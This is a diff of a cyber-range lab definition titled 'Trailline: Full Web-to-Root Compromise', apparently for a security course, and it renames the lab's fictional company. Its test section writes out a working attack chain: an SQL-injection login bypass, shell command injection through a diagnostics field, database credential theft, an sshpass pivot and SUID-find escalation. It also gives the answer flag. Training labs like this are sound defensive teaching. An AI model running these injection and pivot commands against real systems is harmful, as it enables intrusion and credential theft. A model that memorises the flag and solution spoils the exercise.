@@ -1,4 +1,4 @@
-title: 'MedCore Health Systems: Full Web-to-Root Compromise'
+title: 'Trailline: Full Web-to-Root Compromise'
 category: web
 difficulty: advanced
 estimated_time: 90
@@ -20,7 +20,7 @@ learning_concepts:
   - "web application security"
   - "HTTP request and response"
   - "attack surface mapping"
-  - "medcore health systems: full web-to-root compromise"
+  - "trailline health systems: full web-to-root compromise"
   - "enumerate the web application and discover hidden"
 competency_tags:
   - "web.full_web_to_root"
@@ -62,7 +62,7 @@ owner: "OpenCyberRange Curriculum"
 content_version: "2.6.0"
 reviewed_at: "2026-12-07"
 review_status: "content revised for enforced topology; live walkthrough pending"
-description: "MedCore Health Systems runs a clinical data platform with a hidden admin portal, a backend database, and an internal processing server. Chain together directory enumeration, SQL injection, database pivoting, lateral movement, and privilege escalation to prove full compromise across all three systems."
+description: "Trailline runs a clinical data platform with a hidden admin portal, a backend database, and an internal processing server. Chain together directory enumeration, SQL injection, database pivoting, lateral movement, and privilege escalation to prove full compromise across all three systems."
 
 randomize_ip_offsets: true
 visibility: course
@@ -71,10 +71,10 @@ week: 10
 flag: "OCR{1nj3ct_d4t4b4s3_p1v0t_r00t3d}"
 
 scenario: |
-  MedCore Health Systems is a healthcare IT company based in Portland, Oregon.
+  Trailline is a healthcare IT company based in Portland, Oregon.
   They operate a clinical data platform that connects regional hospitals and
   clinics for patient record exchange. The company is preparing for a HITRUST
-  certification audit and has engaged your firm, Blackridge Security, for a
+  certification audit and has engaged your security team for a
   full-scope penetration test.
 
   Your point of contact is Dr. Sarah Okafor (Chief Information Security Officer):
@@ -197,7 +197,7 @@ test:
       expect: "/admin-portal/"
 
     - name: "SQL injection bypasses login authentication"
-      command: "curl -s -c /tmp/mdc-jar -d \"username=' UNION SELECT 1,'admin','x','admin@medcore.com','admin'-- -&password=x\" -L http://{target.webapp}/admin-portal/login 2>&1"
+      command: "curl -s -c /tmp/mdc-jar -d \"username=' UNION SELECT 1,'admin','x','admin@trailline.com','admin'-- -&password=x\" -L http://{target.webapp}/admin-portal/login 2>&1"
       expect: "1nj3ct"
       timeout: 15
 
@@ -214,28 +214,28 @@ test:
 
     - name: "Application tier reaches the database and reads token 2"
       command: >-
-        curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; mysql -h medcore-db -u mdc_admin -p"Mdc_DB_Pr0d#2025" -N -e "SELECT value FROM medcore.audit_tokens WHERE name=\"assessment\""'
+        curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; mysql -h trailline-db -u mdc_admin -p"Mdc_DB_Pr0d#2025" -N -e "SELECT value FROM trailline.audit_tokens WHERE name=\"assessment\""'
         http://{target.webapp}/admin-portal/diagnostics 2>&1
       expect: "d4t4b4s3"
       timeout: 30
 
     - name: "SSH credentials are readable from the database"
       command: >-
-        curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; mysql -h medcore-db -u mdc_admin -p"Mdc_DB_Pr0d#2025" -N -e "SELECT value FROM medcore.system_config WHERE key_name=\"PROC_SSH_PASS\""'
+        curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; mysql -h trailline-db -u mdc_admin -p"Mdc_DB_Pr0d#2025" -N -e "SELECT value FROM trailline.system_config WHERE key_name=\"PROC_SSH_PASS\""'
         http://{target.webapp}/admin-portal/diagnostics 2>&1
       expect: "Pr0c_SSH_2025#"
       timeout: 30
 
     - name: "Pivot from the application tier to the processing server"
       command: >-
-        curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@medcore-proc "cat /home/svcproc/marker.txt"'
+        curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@trailline-proc "cat /home/svcproc/marker.txt"'
         http://{target.webapp}/admin-portal/diagnostics 2>&1
       expect: "p1v0t"
       timeout: 30
 
     - name: "Escalate via SUID find and read token 4"
       command: >-
-        curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@medcore-proc "find . -exec cat /root/flag.txt \; -quit"'
+        curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@trailline-proc "find . -exec cat /root/flag.txt \; -quit"'
         http://{target.webapp}/admin-portal/diagnostics 2>&1
       expect: "r00t3d"
       timeout: 30
@@ -243,9 +243,9 @@ test:
     - name: "Assemble the assessment flag from the four live markers"
       command: >-
         t1=$(curl -s -b /tmp/mdc-jar http://{target.webapp}/admin-portal/dashboard | grep -o '1nj3ct' | head -1);
-        t2=$(curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; mysql -h medcore-db -u mdc_admin -p"Mdc_DB_Pr0d#2025" -N -e "SELECT value FROM medcore.audit_tokens WHERE name=\"assessment\""' http://{target.webapp}/admin-portal/diagnostics | grep -o 'd4t4b4s3' | head -1);
-        t3=$(curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@medcore-proc "cat /home/svcproc/marker.txt"' http://{target.webapp}/admin-portal/diagnostics | grep -o 'p1v0t' | head -1);
-        t4=$(curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@medcore-proc "find . -exec cat /root/flag.txt \; -quit"' http://{target.webapp}/admin-portal/diagnostics | grep -o 'r00t3d' | head -1);
+        t2=$(curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; mysql -h trailline-db -u mdc_admin -p"Mdc_DB_Pr0d#2025" -N -e "SELECT value FROM trailline.audit_tokens WHERE name=\"assessment\""' http://{target.webapp}/admin-portal/diagnostics | grep -o 'd4t4b4s3' | head -1);
+        t3=$(curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@trailline-proc "cat /home/svcproc/marker.txt"' http://{target.webapp}/admin-portal/diagnostics | grep -o 'p1v0t' | head -1);
+        t4=$(curl -s -b /tmp/mdc-jar --get --data-urlencode 'target=127.0.0.1; sshpass -p "Pr0c_SSH_2025#" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null svcproc@trailline-proc "find . -exec cat /root/flag.txt \; -quit"' http://{target.webapp}/admin-portal/diagnostics | grep -o 'r00t3d' | head -1);
         printf 'OCR{%s_%s_%s_%s}\n' "$t1" "$t2" "$t3" "$t4"
       expect: "OCR{1nj3ct_d4t4b4s3_p1v0t_r00t3d}"
       timeout: 60
